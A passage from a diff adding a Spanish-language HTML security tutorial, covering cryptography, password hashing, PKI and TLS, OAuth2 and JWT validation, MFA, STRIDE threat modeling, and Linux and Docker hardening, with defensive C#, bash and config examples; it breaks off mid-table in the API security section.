+      <p>Usa la <strong>misma clave</strong> para cifrar y descifrar. Es rápida y eficiente, ideal para grandes volúmenes de datos. El desafío es la distribución segura de la clave.</p>
+
+      <table>
+        <tr><th>Algoritmo</th><th>Tamaño de clave</th><th>Estado</th></tr>
+        <tr><td>AES-256-GCM</td><td>256 bits</td><td>✅ Estándar actual recomendado (autenticado)</td></tr>
+        <tr><td>AES-256-CBC</td><td>256 bits</td><td>⚠️ Seguro pero requiere HMAC separado para autenticación</td></tr>
+        <tr><td>ChaCha20-Poly1305</td><td>256 bits</td><td>✅ Alternativa moderna, eficiente en software</td></tr>
+        <tr><td>DES / 3DES</td><td>56/168 bits</td><td>❌ Obsoleto, no usar</td></tr>
+        <tr><td>RC4</td><td>Variable</td><td>❌ Roto, prohibido</td></tr>
+      </table>
+
+      <h3>Criptografía Asimétrica</h3>
+      <p>Usa un <strong>par de claves</strong>: pública (se comparte libremente) y privada (se mantiene secreta). Lo cifrado con la pública solo se descifra con la privada correspondiente, y viceversa para firmas digitales.</p>
+
+      <table>
+        <tr><th>Algoritmo</th><th>Tamaño recomendado</th><th>Uso típico</th></tr>
+        <tr><td>RSA</td><td>≥2048 bits (idealmente 4096)</td><td>Cifrado, firmas, certificados TLS legacy</td></tr>
+        <tr><td>ECDSA (curva P-256)</td><td>256 bits (equivalente a RSA-3072)</td><td>Firmas digitales, más eficiente que RSA</td></tr>
+        <tr><td>Ed25519</td><td>256 bits</td><td>Firmas modernas, SSH, muy eficiente</td></tr>
+        <tr><td>ECDH</td><td>256 bits</td><td>Intercambio de claves (Diffie-Hellman sobre curvas elípticas)</td></tr>
+      </table>
+
+      <div class="box box-info">
+        <div class="box-title">📌 Cifrado Híbrido — Lo Mejor de Ambos Mundos</div>
+        <p style="margin:0">TLS y la mayoría de sistemas reales combinan ambos: usan criptografía asimétrica para intercambiar de forma segura una clave simétrica efímera, y luego usan esa clave simétrica (más rápida) para cifrar el grueso de los datos. Esto es exactamente lo que ocurre en el TLS handshake.</p>
+      </div>
+
+<pre data-lang="C#"><code><span class="cm">// Cifrado simétrico autenticado con AES-GCM</span>
+<span class="kw">using var</span> aes = <span class="kw">new</span> <span class="ty">AesGcm</span>(claveDe32Bytes, tagSizeInBytes: <span class="nm">16</span>);
+
+<span class="kw">byte</span>[] nonce = <span class="ty">RandomNumberGenerator</span>.<span class="fn">GetBytes</span>(<span class="nm">12</span>);  <span class="cm">// nunca reutilizar el nonce</span>
+<span class="kw">byte</span>[] ciphertext = <span class="kw">new byte</span>[plaintext.Length];
+<span class="kw">byte</span>[] tag = <span class="kw">new byte</span>[<span class="nm">16</span>];
+
+aes.<span class="fn">Encrypt</span>(nonce, plaintext, ciphertext, tag);
+<span class="cm">// Almacenar: nonce + ciphertext + tag (todos necesarios para descifrar)</span>
+
+<span class="cm">// Descifrar y verificar autenticidad en un solo paso</span>
+<span class="kw">byte</span>[] decrypted = <span class="kw">new byte</span>[ciphertext.Length];
+aes.<span class="fn">Decrypt</span>(nonce, ciphertext, tag, decrypted);
+<span class="cm">// Lanza excepción si el tag no coincide (datos modificados)</span></code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 6. HASHES -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="hashes">
+      <h2><span class="section-num">06</span>Hashes y Almacenamiento de Contraseñas</h2>
+      <div class="topic-divider"></div>
+
+      <p>Un <strong>hash</strong> criptográfico produce una salida de tamaño fijo a partir de cualquier entrada, de forma determinística y (idealmente) irreversible. Para contraseñas, se necesitan algoritmos específicamente diseñados para ser <em>lentos</em>, lo que dificulta los ataques de fuerza bruta.</p>
+
+      <h3>Hashes Generales (Integridad) vs Hashes de Contraseñas</h3>
+      <table>
+        <tr><th>Uso</th><th>Algoritmo correcto</th><th>Por qué</th></tr>
+        <tr><td>Verificar integridad de archivo</td><td>SHA-256, SHA-3</td><td>Rápido es deseable aquí</td></tr>
+        <tr><td>Firma digital</td><td>SHA-256 + RSA/ECDSA</td><td>Rapidez + criptografía asimétrica</td></tr>
+        <tr><td>Almacenar contraseñas</td><td><strong>Argon2id</strong>, bcrypt, PBKDF2</td><td>Deben ser deliberadamente lentos y con memoria</td></tr>
+      </table>
+
+      <div class="box box-danger">
+        <div class="box-title">🚫 NUNCA usar MD5 o SHA-1/SHA-256 directo para contraseñas</div>
+        <p style="margin:0">MD5 y SHA-1 están criptográficamente rotos para muchos usos. Pero incluso SHA-256 (seguro como hash general) es <strong>inadecuado para contraseñas</strong>: es demasiado rápido. Un atacante con GPUs puede probar miles de millones de contraseñas por segundo contra un hash SHA-256 robado. Los algoritmos de hash de contraseñas deben ser deliberadamente costosos.</p>
+      </div>
+
+<pre data-lang="C#"><code><span class="cm">// ✅ Argon2id (recomendado por OWASP 2024) — usar librería Konscious.Security.Cryptography</span>
+<span class="kw">using</span> Konscious.Security.Cryptography;
+
+<span class="kw">byte</span>[] salt = <span class="ty">RandomNumberGenerator</span>.<span class="fn">GetBytes</span>(<span class="nm">16</span>);
+
+<span class="kw">using var</span> argon2 = <span class="kw">new</span> <span class="ty">Argon2id</span>(<span class="ty">Encoding</span>.UTF8.<span class="fn">GetBytes</span>(password))
+{
+    Salt = salt,
+    DegreeOfParallelism = <span class="nm">4</span>,   <span class="cm">// threads</span>
+    Iterations = <span class="nm">3</span>,
+    MemorySize = <span class="nm">65536</span>        <span class="cm">// 64 MB — dificulta ataques con GPU/ASIC</span>
+};
+
+<span class="kw">byte</span>[] hash = <span class="kw">await</span> argon2.<span class="fn">GetBytesAsync</span>(<span class="nm">32</span>);
+<span class="cm">// Almacenar: salt + hash + parámetros (iterations, memory, parallelism)</span>
+
+<span class="cm">// ✅ Alternativa ampliamente soportada: PBKDF2 (built-in en .NET)</span>
+<span class="kw">byte</span>[] hashPbkdf2 = <span class="ty">Rfc2898DeriveBytes</span>.<span class="fn">Pbkdf2</span>(
+    password, salt,
+    iterations: <span class="nm">600_000</span>,    <span class="cm">// OWASP 2023: mínimo 600k para SHA256</span>
+    <span class="ty">HashAlgorithmName</span>.SHA256,
+    outputLength: <span class="nm">32</span>);
+
+<span class="cm">// ✅ bcrypt (BCrypt.Net-Next) — simple y probado</span>
+<span class="kw">string</span> hashBcrypt = <span class="ty">BCrypt</span>.<span class="fn">HashPassword</span>(password, workFactor: <span class="nm">12</span>);
+<span class="kw">bool</span> esValido = <span class="ty">BCrypt</span>.<span class="fn">Verify</span>(password, hashBcrypt);</code></pre>
+
+      <h3>Salt — Por Qué es Obligatorio</h3>
+      <p>El <strong>salt</strong> es un valor aleatorio único por usuario, almacenado junto al hash. Sin salt, dos usuarios con la misma contraseña tendrían el mismo hash, y un atacante podría usar <em>rainbow tables</em> (tablas precomputadas) para revertir hashes comunes instantáneamente. Con salt único, cada hash debe ser atacado individualmente.</p>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 7. PKI -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="pki">
+      <h2><span class="section-num">07</span>PKI y Certificados X.509</h2>
+      <div class="topic-divider"></div>
+
+      <p>La <strong>Infraestructura de Clave Pública (PKI)</strong> es el sistema que permite verificar que una clave pública realmente pertenece a quien dice ser. Resuelve el problema fundamental de la criptografía asimétrica: ¿cómo sé que esta clave pública es realmente del servidor con el que quiero comunicarme?</p>
+
+      <h3>Cadena de Confianza</h3>
+      <div class="diagram">
+        <div class="diagram-title">Jerarquía de Certificados</div>
+        <div style="display:flex;flex-direction:column;align-items:center;gap:8px">
+          <div style="background:rgba(0,230,118,.1);border:1px solid rgba(0,230,118,.3);border-radius:8px;padding:10px 24px;color:var(--green);font-family:'JetBrains Mono',monospace;font-size:12px">Root CA (autofirmado, confiado por el OS/navegador)</div>
+          <div style="color:var(--t3)">↓ firma</div>
+          <div style="background:rgba(59,130,246,.1);border:1px solid rgba(59,130,246,.3);border-radius:8px;padding:10px 24px;color:var(--blue);font-family:'JetBrains Mono',monospace;font-size:12px">Intermediate CA</div>
+          <div style="color:var(--t3)">↓ firma</div>
+          <div style="background:rgba(255,214,10,.1);border:1px solid rgba(255,214,10,.3);border-radius:8px;padding:10px 24px;color:var(--yellow);font-family:'JetBrains Mono',monospace;font-size:12px">Certificado del servidor (ej: miapp.com)</div>
+        </div>
+      </div>
+
+      <p>El navegador verifica esta cadena hasta llegar a un <strong>Root CA</strong> que ya confía (preinstalado en el OS/navegador). Si la cadena es válida y no expiró, el certificado es confiable.</p>
+
+      <h3>Contenido de un Certificado X.509</h3>
+      <ul>
+        <li><strong>Subject</strong>: a quién pertenece (Common Name / Subject Alternative Names).</li>
+        <li><strong>Issuer</strong>: quién lo firmó (la CA).</li>
+        <li><strong>Validity period</strong>: fechas de inicio y expiración (Let's Encrypt: 90 días; otros: hasta 1 año).</li>
+        <li><strong>Public Key</strong>: la clave pública del subject.</li>
+        <li><strong>Signature</strong>: la firma de la CA sobre todo el contenido anterior.</li>
+      </ul>
+
+<pre data-lang="bash"><code><span class="cm"># Inspeccionar un certificado</span>
+openssl x509 -in certificado.pem -text -noout
+
+<span class="cm"># Verificar la cadena de confianza completa</span>
+openssl verify -CAfile ca-chain.pem certificado.pem
+
+<span class="cm"># Generar un CSR (Certificate Signing Request)</span>
+openssl req -new -newkey rsa:2048 -nodes \
+    -keyout privada.key -out solicitud.csr \
+    -subj "/CN=miapp.com/O=MiEmpresa"
+
+<span class="cm"># Verificar fecha de expiración de un certificado en un sitio</span>
+echo | openssl s_client -connect miapp.com:443 2>/dev/null | \
+    openssl x509 -noout -dates</code></pre>
+
+      <h3>mTLS — Mutual TLS</h3>
+      <p>En mTLS, <strong>ambas partes</strong> presentan certificados: el cliente verifica al servidor (TLS normal) Y el servidor verifica al cliente. Es el estándar para comunicación segura entre microservicios (service mesh como Istio lo implementa automáticamente).</p>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 8. TLS -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="tls">
+      <h2><span class="section-num">08</span>TLS — Transport Layer Security</h2>
+      <div class="topic-divider"></div>
+
+      <p><strong>TLS</strong> (sucesor de SSL) cifra la comunicación entre cliente y servidor, garantizando confidencialidad, integridad, y autenticidad del servidor (y opcionalmente del cliente).</p>
+
+      <h3>TLS 1.3 Handshake (Simplificado)</h3>
+      <div class="diagram">
+        <div class="diagram-title">TLS 1.3 — Handshake en 1 Round Trip</div>
+        <div class="handshake">
+          <div class="hs-row">
+            <div class="hs-client">Cliente</div>
+            <div class="hs-arrow">
+              <div class="hs-arrow-line"></div>
+              <div class="hs-arrow-label">ClientHello + key_share →</div>
+            </div>
+            <div class="hs-server">Servidor</div>
+          </div>
+          <div class="hs-row">
+            <div class="hs-client"></div>
+            <div class="hs-arrow">
+              <div class="hs-arrow-line"></div>
+              <div class="hs-arrow-label">← ServerHello + cert + Finished</div>
+            </div>
+            <div class="hs-server"></div>
+          </div>
+          <div class="hs-row">
+            <div class="hs-client"></div>
+            <div class="hs-arrow">
+              <div class="hs-arrow-line"></div>
+              <div class="hs-arrow-label">Finished + Application Data →</div>
+            </div>
+            <div class="hs-server"></div>
+          </div>
+        </div>
+        <div style="font-size:11px;color:var(--t3);margin-top:10px">TLS 1.2 necesitaba 2 round trips. TLS 1.3 reduce la latencia a 1, y soporta 0-RTT con resumption.</div>
+      </div>
+
+      <h3>Lo que TLS Garantiza</h3>
+      <ul>
+        <li><strong>Confidencialidad</strong>: los datos están cifrados, nadie en la red puede leerlos.</li>
+        <li><strong>Integridad</strong>: cualquier modificación de los datos en tránsito es detectada (AEAD ciphers).</li>
+        <li><strong>Autenticación del servidor</strong>: el cliente verifica que está hablando con el servidor real (vía certificado).</li>
+        <li><strong>Forward Secrecy</strong>: TLS 1.3 usa siempre Ephemeral Diffie-Hellman — si la clave privada del servidor se compromete en el futuro, las sesiones pasadas siguen siendo seguras.</li>
+      </ul>
+
+<pre data-lang="C#"><code><span class="cm">// Configurar TLS mínimo en Kestrel (ASP.NET Core)</span>
+builder.WebHost.<span class="fn">ConfigureKestrel</span>(options =>
+{
+    options.<span class="fn">ConfigureHttpsDefaults</span>(httpsOptions =>
+    {
+        httpsOptions.SslProtocols = <span class="ty">SslProtocols</span>.Tls13 | <span class="ty">SslProtocols</span>.Tls12;
+        <span class="cm">// Nunca permitir TLS 1.0, 1.1 ni SSL — están rotos</span>
+    });
+});
+
+<span class="cm">// HSTS: forzar HTTPS, prevenir downgrade attacks</span>
+builder.Services.<span class="fn">AddHsts</span>(options =>
+{
+    options.MaxAge = <span class="ty">TimeSpan</span>.<span class="fn">FromDays</span>(<span class="nm">365</span>);
+    options.IncludeSubDomains = <span class="bool">true</span>;
+    options.Preload = <span class="bool">true</span>;  <span class="cm">// incluir en HSTS preload list de navegadores</span>
+});
+app.<span class="fn">UseHsts</span>();</code></pre>
+
+      <div class="box box-warn">
+        <div class="box-title">⚠️ Cipher Suites Obsoletos a Evitar</div>
+        <p style="margin:0">Deshabilitar: RC4, DES, 3DES, exportación de cifrados débiles, cualquier suite sin Forward Secrecy (sin DHE/ECDHE). Usar solo cipher suites AEAD (AES-GCM, ChaCha20-Poly1305) con ECDHE. Herramientas como <code>testssl.sh</code> o SSL Labs (ssllabs.com) auditan la configuración TLS de un servidor.</p>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 9. OAUTH2 SEGURIDAD -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="oauth-sec">
+      <h2><span class="section-num">09</span>OAuth2 — Seguridad</h2>
+      <div class="topic-divider"></div>
+
+      <h3>PKCE — Proof Key for Code Exchange</h3>
+      <p>PKCE protege el flujo Authorization Code en clientes públicos (SPAs, apps móviles) que no pueden guardar un client secret de forma segura. Previene que un atacante que intercepte el authorization code lo intercambie por un token.</p>
+
+<pre data-lang="text"><code>1. Cliente genera code_verifier (aleatorio) y code_challenge = SHA256(code_verifier)
+2. Cliente envía code_challenge en la solicitud de autorización
+3. Servidor de autorización almacena el code_challenge junto al auth code
+4. Cliente recibe el authorization code
+5. Cliente intercambia el code + code_verifier (el original, no el hash) por el token
+6. Servidor verifica: SHA256(code_verifier) == code_challenge almacenado
+   → Si un atacante interceptó solo el code, no tiene el code_verifier original</code></pre>
+
+      <h3>Validación de Redirect URI</h3>
+      <p>El servidor de autorización debe validar el <code>redirect_uri</code> contra una <strong>whitelist exacta</strong> registrada para el cliente. Permitir wildcards o validación parcial permite ataques de <em>open redirect</em> que roban códigos de autorización.</p>
+
+      <div class="box box-danger">
+        <div class="box-title">🚫 State Parameter — Prevenir CSRF en OAuth</div>
+        <p style="margin:0">El parámetro <code>state</code> debe ser un valor aleatorio único por solicitud, almacenado en sesión, y verificado al recibir el callback. Sin esto, un atacante puede iniciar su propio flujo OAuth y engañar a la víctima para que complete la autorización, vinculando la cuenta del atacante a la sesión de la víctima.</p>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 10. JWT VULNERABILIDADES -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="jwt-sec">
+      <h2><span class="section-num">10</span>JWT — Vulnerabilidades Comunes</h2>
+      <div class="topic-divider"></div>
+
+      <h3>Algorithm Confusion Attack</h3>
+      <p>Si el servidor acepta el algoritmo especificado en el header del JWT sin restricción, un atacante puede cambiar de RS256 (asimétrico) a HS256 (simétrico) y firmar el token usando la <strong>clave pública</strong> (que es conocida) como si fuera la clave secreta de HMAC.</p>
+
+<pre data-lang="C#"><code><span class="cm">// ✅ SEGURO: especificar explícitamente los algoritmos válidos</span>
+<span class="kw">var</span> validationParameters = <span class="kw">new</span> <span class="ty">TokenValidationParameters</span>
+{
+    ValidAlgorithms = <span class="kw">new</span>[] { <span class="ty">SecurityAlgorithms</span>.RsaSha256 },  <span class="cm">// SOLO este</span>
+    <span class="cm">// nunca dejar que el header "alg" del token decida</span>
+};</code></pre>
+
+      <h3>"None" Algorithm Attack</h3>
+      <p>Algunas librerías mal configuradas aceptan <code>"alg": "none"</code> en el header, lo que significa que el token no tiene firma. Un atacante puede crear cualquier payload sin necesitar ninguna clave. Las librerías modernas rechazan esto por defecto, pero es crítico verificarlo explícitamente.</p>
+
+      <h3>Checklist de Validación de JWT</h3>
+      <div class="check-list">
+        <div class="check-list-title">Validaciones Obligatorias al Aceptar un JWT</div>
+        <ul>
+          <li><span class="cl-icon">✅</span>Verificar la firma con el algoritmo esperado (no confiar en el header alg)</li>
+          <li><span class="cl-icon">✅</span>Validar <code>exp</code> (expiración) — rechazar tokens expirados</li>
+          <li><span class="cl-icon">✅</span>Validar <code>iss</code> (issuer) — solo aceptar tokens de issuers conocidos</li>
+          <li><span class="cl-icon">✅</span>Validar <code>aud</code> (audience) — el token debe ser para esta API</li>
+          <li><span class="cl-icon">✅</span>Validar <code>nbf</code> (not before) si está presente</li>
+          <li><span class="cl-icon">✅</span>No almacenar datos sensibles en el payload (es Base64, no cifrado)</li>
+          <li><span class="cl-icon">✅</span>Usar tiempos de expiración cortos (15-60 min) + refresh tokens</li>
+          <li><span class="cl-icon">✅</span>Considerar blacklist de jti en Redis para revocación inmediata</li>
+        </ul>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 11. MFA -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="mfa">
+      <h2><span class="section-num">11</span>MFA y 2FA</h2>
+      <div class="topic-divider"></div>
+
+      <p>La <strong>Autenticación Multi-Factor</strong> requiere dos o más factores de verificación independientes: algo que sabes (contraseña), algo que tienes (teléfono, token hardware), algo que eres (biometría).</p>
+
+      <table>
+        <tr><th>Método</th><th>Seguridad</th><th>Comentario</th></tr>
+        <tr><td>SMS OTP</td><td>Baja-Media</td><td>Vulnerable a SIM swapping. Mejor que nada, pero no es robusto.</td></tr>
+        <tr><td>TOTP (Google Authenticator, Authy)</td><td>Alta</td><td>Código de 6 dígitos basado en tiempo + secreto compartido. Estándar RFC 6238.</td></tr>
+        <tr><td>Push notification (app dedicada)</td><td>Alta</td><td>Aprobar/rechazar desde el dispositivo. UX superior a TOTP.</td></tr>
+        <tr><td>WebAuthn / FIDO2 (llaves de seguridad, biometría)</td><td>Muy Alta</td><td>Resistente a phishing — la clave criptográfica nunca sale del dispositivo.</td></tr>
+      </table>
+
+<pre data-lang="C#"><code><span class="cm">// Generar secreto TOTP y código QR (usando OtpNet)</span>
+<span class="kw">using</span> OtpNet;
+
+<span class="kw">var</span> secretKey = <span class="ty">KeyGeneration</span>.<span class="fn">GenerateRandomKey</span>(<span class="nm">20</span>);
+<span class="kw">var</span> base32Secret = <span class="ty">Base32Encoding</span>.<span class="fn">ToString</span>(secretKey);
+
+<span class="cm">// URI para generar el QR code (compatible con Google Authenticator)</span>
+<span class="kw">var</span> totpUri = $<span class="st">"otpauth://totp/MiApp:{usuario.Email}?secret={base32Secret}&issuer=MiApp"</span>;
+
+<span class="cm">// Verificar el código ingresado por el usuario</span>
+<span class="kw">var</span> totp = <span class="kw">new</span> <span class="ty">Totp</span>(secretKey);
+<span class="kw">bool</span> esValido = totp.<span class="fn">VerifyTotp</span>(codigoIngresado, <span class="kw">out long</span> timeStepMatched,
+    <span class="kw">new</span> <span class="ty">VerificationWindow</span>(previous: <span class="nm">1</span>, future: <span class="nm">1</span>));  <span class="cm">// tolerancia de reloj</span></code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 12. THREAT MODELING -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="threat-modeling">
+      <h2><span class="section-num">12</span>Threat Modeling</h2>
+      <div class="topic-divider"></div>
+
+      <p>El <strong>Threat Modeling</strong> es el proceso sistemático de identificar amenazas potenciales antes de construir el sistema, no después. Se realiza idealmente en la fase de diseño.</p>
+
+      <h3>Proceso de Threat Modeling</h3>
+      <ol>
+        <li><strong>Diagramar el sistema</strong>: identificar componentes, flujos de datos, fronteras de confianza (Data Flow Diagrams).</li>
+        <li><strong>Identificar amenazas</strong>: usando un framework como STRIDE (siguiente sección).</li>
+        <li><strong>Mitigar</strong>: para cada amenaza, definir un control específico.</li>
+        <li><strong>Validar</strong>: revisar que las mitigaciones se implementaron correctamente.</li>
+      </ol>
+
+      <h3>Fronteras de Confianza (Trust Boundaries)</h3>
+      <p>Una frontera de confianza es cualquier punto donde los datos cruzan de un nivel de confianza a otro: cliente → servidor, servidor → base de datos, microservicio A → microservicio B. Cada frontera es un punto donde se deben aplicar validaciones — nunca confiar en datos que cruzaron una frontera sin verificarlos.</p>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 13. STRIDE -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="stride">
+      <h2><span class="section-num">13</span>STRIDE</h2>
+      <div class="topic-divider"></div>
+
+      <p><strong>STRIDE</strong> (creado por Microsoft) es un framework mnemotécnico para categorizar amenazas durante el threat modeling.</p>
+
+      <table>
+        <tr><th>Letra</th><th>Amenaza</th><th>Propiedad violada</th><th>Mitigación típica</th></tr>
+        <tr><td><strong>S</strong></td><td>Spoofing (suplantación)</td><td>Autenticación</td><td>MFA, certificados, firmas digitales</td></tr>
+        <tr><td><strong>T</strong></td><td>Tampering (manipulación)</td><td>Integridad</td><td>Hashes, firmas, checksums, HMAC</td></tr>
+        <tr><td><strong>R</strong></td><td>Repudiation (repudio)</td><td>No-repudio</td><td>Logs de auditoría firmados, timestamps</td></tr>
+        <tr><td><strong>I</strong></td><td>Information Disclosure (divulgación)</td><td>Confidencialidad</td><td>Cifrado, control de acceso, minimizar exposición</td></tr>
+        <tr><td><strong>D</strong></td><td>Denial of Service</td><td>Disponibilidad</td><td>Rate limiting, WAF, auto-scaling, CDN</td></tr>
+        <tr><td><strong>E</strong></td><td>Elevation of Privilege</td><td>Autorización</td><td>Principio de mínimo privilegio, RBAC, validación de permisos</td></tr>
+      </table>
+
+<pre data-lang="text"><code>Ejemplo de Threat Model — Endpoint de transferencia bancaria
+
+Componente: POST /api/transferencias
+Trust Boundary: Cliente (no confiable) → API (confiable) → BD (confiable)
+
+S - Spoofing: ¿puede alguien hacerse pasar por otro usuario?
+    → Mitigación: JWT validado + verificar que el usuario del token = dueño de la cuenta origen
+
+T - Tampering: ¿puede modificarse el monto en tránsito?
+    → Mitigación: TLS 1.3 + validación server-side del monto (nunca confiar en el cliente)
+
+R - Repudiation: ¿puede el usuario negar haber hecho la transferencia?
+    → Mitigación: Log de auditoría con IP, timestamp, user-agent, firmado/inmutable
+
+I - Information Disclosure: ¿se expone el saldo de otra cuenta en el error?
+    → Mitigación: mensajes de error genéricos, no revelar si la cuenta destino existe
+
+D - DoS: ¿pueden saturar el endpoint con requests?
+    → Mitigación: Rate limiting por usuario (ej: máx 10 transferencias/minuto)
+
+E - Elevation of Privilege: ¿puede un usuario transferir desde una cuenta que no es suya?
+    → Mitigación: verificar ownership de la cuenta origen en cada request (no solo en el login)</code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 14. HARDENING -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="hardening">
+      <h2><span class="section-num">14</span>Hardening de Infraestructura</h2>
+      <div class="topic-divider"></div>
+
+      <h3>Hardening de Servidores Linux</h3>
+<pre data-lang="bash"><code><span class="cm"># Deshabilitar login root por SSH</span>
+<span class="cm"># /etc/ssh/sshd_config</span>
+PermitRootLogin no
+PasswordAuthentication no       <span class="cm"># solo autenticación por clave</span>
+Port 2222                       <span class="cm"># cambiar puerto default (oscuridad, no seguridad real)</span>
+MaxAuthTries 3
+
+<span class="cm"># Firewall: solo abrir lo necesario</span>
+ufw default deny incoming
+ufw default allow outgoing
+ufw allow 22/tcp   <span class="cm"># o el puerto SSH custom</span>
+ufw allow 443/tcp
+ufw enable
+
+<span class="cm"># Fail2ban: bloquear IPs tras intentos fallidos</span>
+apt install fail2ban
+<span class="cm"># /etc/fail2ban/jail.local</span>
+<span class="cm"># [sshd]</span>
+<span class="cm"># enabled = true</span>
+<span class="cm"># maxretry = 3</span>
+<span class="cm"># bantime = 3600</span>
+
+<span class="cm"># Actualizaciones automáticas de seguridad</span>
+apt install unattended-upgrades
+dpkg-reconfigure unattended-upgrades</code></pre>
+
+      <h3>Hardening de Contenedores Docker</h3>
+<pre data-lang="dockerfile"><code><span class="cm"># Usar imágenes base mínimas y verificadas</span>
+FROM mcr.microsoft.com/dotnet/aspnet:8.0-alpine
+
+<span class="cm"># Ejecutar como usuario no-root</span>
+RUN addgroup -g 1000 appgroup && adduser -u 1000 -G appgroup -D appuser
+USER appuser
+
+<span class="cm"># No exponer puertos innecesarios</span>
+EXPOSE 8080
+
+<span class="cm"># Escanear imágenes en CI/CD</span>
+<span class="cm"># trivy image miapp:latest</span>
+<span class="cm"># docker scout cves miapp:latest</span></code></pre>
+
+<pre data-lang="yaml"><code><span class="cm"># docker-compose.yml — hardening</span>
+services:
+  api:
+    image: miapp:latest
+    read_only: true              <span class="cm"># filesystem de solo lectura</span>
+    security_opt:
+      - no-new-privileges:true
+    cap_drop:
+      - ALL                       <span class="cm"># eliminar todas las capabilities</span>
+    cap_add:
+      - NET_BIND_SERVICE           <span class="cm"># solo las necesarias</span>
+    deploy:
+      resources:
+        limits:
+          memory: 512M
+          cpus: "0.5"</code></pre>
+
+      <h3>Security Headers HTTP Esenciales</h3>
+      <table>
+        <tr><th>Header</th><th>Propósito</th></tr>
+        <tr><td><code>Strict-Transport-Security</code></td><td>Forzar HTTPS, prevenir downgrade</td></tr>
+        <tr><td><code>X-Content-Type-Options: nosniff</code></td><td>Prevenir MIME sniffing</td></tr>
+        <tr><td><code>X-Frame-Options: DENY</code></td><td>Prevenir clickjacking (embeber en iframe)</td></tr>
+        <tr><td><code>Content-Security-Policy</code></td><td>Restringir fuentes de scripts/recursos</td></tr>
+        <tr><td><code>Referrer-Policy</code></td><td>Controlar qué información de referrer se envía</td></tr>
+        <tr><td><code>Permissions-Policy</code></td><td>Deshabilitar APIs del navegador no usadas (cámara, geolocalización)</td></tr>
+      </table>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 15. SEGURIDAD BACKEND -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="seguridad-backend">
+      <h2><span class="section-num">15</span>Seguridad Backend</h2>
+      <div class="topic-divider"></div>
+
+<pre data-lang="C#"><code><span class="cm">// Rate Limiting nativo en .NET 8</span>
+builder.Services.<span class="fn">AddRateLimiter</span>(options =>
+{
+    options.<span class="fn">AddFixedWindowLimiter</span>(<span class="st">"login"</span>, opt =>
+    {
+        opt.PermitLimit = <span class="nm">5</span>;
+        opt.Window = <span class="ty">TimeSpan</span>.<span class="fn">FromMinutes</span>(<span class="nm">1</span>);
+        opt.QueueLimit = <span class="nm">0</span>;  <span class="cm">// rechazar inmediatamente, no encolar</span>
+    });
+
+    options.<span class="fn">AddSlidingWindowLimiter</span>(<span class="st">"api"</span>, opt =>
+    {
+        opt.PermitLimit = <span class="nm">100</span>;
+        opt.Window = <span class="ty">TimeSpan</span>.<span class="fn">FromMinutes</span>(<span class="nm">1</span>);
+        opt.SegmentsPerWindow = <span class="nm">4</span>;
+    });
+
+    options.RejectionStatusCode = <span class="nm">429</span>;
+});
+
+app.<span class="fn">MapPost</span>(<span class="st">"/login"</span>, <span class="fn">LoginHandler</span>).<span class="fn">RequireRateLimiting</span>(<span class="st">"login"</span>);
+
+<span class="cm">// Validación estricta de entrada (defense in depth)</span>
+<span class="kw">public class</span> <span class="ty">CrearUsuarioRequest</span>
+{
+    [<span class="at">Required</span>, <span class="at">EmailAddress</span>, <span class="at">MaxLength</span>(<span class="nm">256</span>)]
+    <span class="kw">public string</span> Email { <span class="kw">get; set;</span> } = <span class="st">""</span>;
+
+    [<span class="at">Required</span>, <span class="at">MinLength</span>(<span class="nm">12</span>), <span class="at">MaxLength</span>(<span class="nm">128</span>)]
+    [<span class="at">RegularExpression</span>(<span class="st">@"^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[!@#$%^&*]).+$"</span>)]
+    <span class="kw">public string</span> Password { <span class="kw">get; set;</span> } = <span class="st">""</span>;
+}
+
+<span class="cm">// No revelar información en mensajes de error</span>
+<span class="cm">// ❌ "El usuario no existe"  / "Contraseña incorrecta"  → permite enumerar usuarios</span>
+<span class="cm">// ✅ "Email o contraseña incorrectos" → mensaje genérico siempre</span>
+
+<span class="cm">// Logging seguro — nunca loggear secretos</span>
+logger.<span class="fn">LogInformation</span>(<span class="st">"Login exitoso para usuario {UserId}"</span>, usuario.Id);
+<span class="cm">// ❌ NUNCA: logger.LogInformation("Password: {Password}", password);</span></code></pre>
+
+      <div class="box box-success">
+        <div class="box-title">✅ Principio de Mínimo Privilegio en Backend</div>
+        <ul style="margin:0">
+          <li>El usuario de BD de la aplicación NO debe tener permisos DROP, ALTER, TRUNCATE.</li>
+          <li>Cada microservicio debe tener credenciales propias, no compartidas.</li>
+          <li>Los Service Accounts en Kubernetes deben tener RBAC mínimo necesario.</li>
+          <li>Las API keys de terceros deben tener scope limitado al mínimo necesario.</li>
+        </ul>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 16. SEGURIDAD API -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="seguridad-api">
+      <h2><span class="section-num">16</span>Seguridad de APIs</h2>
+      <div class="topic-divider"></div>
+
+      <h3>OWASP API Security Top 10</h3>
+      <table>
+        <tr><th>Riesgo</th><th>Descripción</th></tr>
